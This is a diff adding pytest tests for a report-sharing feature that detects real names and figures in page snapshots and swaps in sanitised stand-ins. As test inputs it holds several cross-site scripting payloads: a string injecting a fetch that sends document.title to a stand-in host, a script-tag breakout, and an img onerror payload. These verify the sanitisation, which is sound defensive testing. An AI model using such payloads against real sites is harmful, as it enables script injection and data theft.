@@ -240,6 +240,59 @@ def test_a_name_is_not_found_inside_a_longer_word():
     assert sample.find_leaks(snapshot, {}, ["Solo"]) == []
 
 
+def test_a_name_is_found_where_no_space_sets_it_apart():
+    # 山田商店 has a particle straight after it, and two characters are a name.
+    snapshot = {"title": "山田商店の売上", "run": {"verdict": "佐藤は好調"}, "meta": {}}
+    assert sample.clean_terms(["佐藤", "EU"]) == ["佐藤"]
+    assert {leak["text"] for leak in sample.find_leaks(snapshot, {}, ["山田商店", "佐藤"])} == {"山田商店", "佐藤"}
+
+
+@pytest.mark.parametrize("written", [
+    "<p>Solo brand\n   EU leads</p>",                  # broken over a line
+    "<p>Solo&nbsp;brand&#32;EU leads</p>",              # spaces written as entities
+    "<p>Solo <b>brand</b> EU leads</p>",                # broken by a tag
+    '<img alt="Solo brand EU, last month">',            # in an attribute
+])
+def test_a_name_is_found_however_the_page_writes_it(written):
+    snapshot = {"run": {}, "meta": {"page": f"<html><body>{written}</body></html>"}}
+    assert [leak["text"] for leak in sample.find_leaks(snapshot, {}, ["Solo brand EU"])] == ["Solo brand EU"]
+    # Broken by a tag it is found and cannot be changed by a replace: the
+    # link stays refused, which is the safe way to be wrong.
+    swapped = sample.swap_names(snapshot, {"Solo brand EU": "Brand search"}, everywhere=True)
+    assert bool(sample.find_leaks(swapped, {}, ["Solo brand EU"])) == ("<b>" in written)
+
+
+def test_a_name_written_with_an_entity_is_found_and_changed():
+    page = "<html><body><p>Fisher &amp; Sons leads</p><script>const n = 1;</script></body></html>"
+    snapshot = {"run": {}, "meta": {"page": page}}
+    assert [leak["text"] for leak in sample.find_leaks(snapshot, {}, ["Fisher & Sons"])] == ["Fisher & Sons"]
+    for everywhere in (False, True):
+        swapped = sample.swap_names(snapshot, {"Fisher & Sons": "Sample Co"}, everywhere=everywhere)
+        assert "<p>Sample Co leads</p>" in swapped["meta"]["page"]
+        assert sample.find_leaks(swapped, {}, ["Fisher & Sons"]) == []
+
+
+@pytest.mark.parametrize("hidden", [
+    '<span title="$4,626.50 in all">Spend</span>',      # a tooltip
+    '<div data-value="4626.5" class="bar"></div>',      # what a chart draws from
+    "<!-- total 4626.5 -->",                             # a comment
+    "<style>.bar::after{content:'4626.5'}</style>",     # a style
+    '<template><b>4626.5</b></template>',               # a template
+])
+def test_a_real_figure_is_found_outside_the_pages_words(hidden):
+    snapshot = {"run": SAMPLE, "meta": {"page": f"<html><body>{hidden}</body></html>"}}
+    leaks = sample.find_leaks(snapshot, REAL, [])
+    assert [(leak["kind"], leak["where"]) for leak in leaks] == [("figure", "page")]
+
+
+def test_a_stand_in_is_plain_words_wherever_it_is_written():
+    assert sample.plain_name("Joe's <b>& Co</b>") == "Joes b and Co/b"
+    assert sample.plain_name('"; fetch(`//x.test/${document.title}`); "') == "; fetch(//x.test/$document.title);"
+    page = '<html><body><p>Solo brand EU</p><script>const KNOWN = "Solo brand EU";</script></body></html>'
+    swapped = sample.swap_names({"run": {}, "meta": {"page": page}}, {"Solo brand EU": '</script><script>alert("x")//'}, everywhere=True)
+    assert swapped["meta"]["page"].count("<script>") == 1 and "alert(x)" in swapped["meta"]["page"]
+
+
 def test_a_page_keeps_its_script_when_names_are_swapped_and_the_check_finds_what_stays(db, project, owner):
     row = _report(db, project, owner, page=PAGE)
     swaps = {swap.real: swap.sample for swap in NAMES}
@@ -348,6 +401,21 @@ def test_a_real_name_left_blocks_publishing_until_the_sharer_changes_it(db, proj
     fixed = client.post(f"/api/user/shares/{draft['id']}/fix", json={"replace": {"Solo brand EU": "Brand search"}}).json()
     assert fixed["leaks"] == [] and 'const KNOWN = "Brand search"' in fixed["snapshot"]["meta"]["page"]
     assert client.post(f"/api/user/shares/{draft['id']}/publish").json()["status"] == STATUS_LIVE
+
+
+def test_only_a_name_the_check_flagged_can_be_replaced(db, project, owner, monkeypatch):
+    row = _report(db, project, owner, page=PAGE.replace("$610", "a lot").replace("const total = 4626.5;", ""))
+    client = _client(db, owner, monkeypatch)
+    draft = client.post("/api/user/shares", json={"artifact_id": str(row.id)}).json()
+    before = draft["snapshot"]["meta"]["page"]
+    # "leads" is a word on the page, not a name the check found: replacing it
+    # would be writing into a public page, which this route is not for.
+    same = client.post(f"/api/user/shares/{draft['id']}/fix", json={"replace": {"leads": "<img src=x onerror=alert(1)>"}}).json()
+    assert same["snapshot"]["meta"]["page"] == before
+    # A flagged name is replaced, and what it becomes carries no markup.
+    fixed = client.post(f"/api/user/shares/{draft['id']}/fix", json={"replace": {"solo brand eu": "<i>Brand</i> search"}}).json()
+    assert fixed["leaks"] == [] and "<i>" not in fixed["snapshot"]["meta"]["page"]
+    assert 'const KNOWN = "iBrand/i search"' in fixed["snapshot"]["meta"]["page"]
 
 
 def test_a_flagged_figure_can_be_kept_by_the_sharer_and_a_name_never(db, project, owner, monkeypatch):
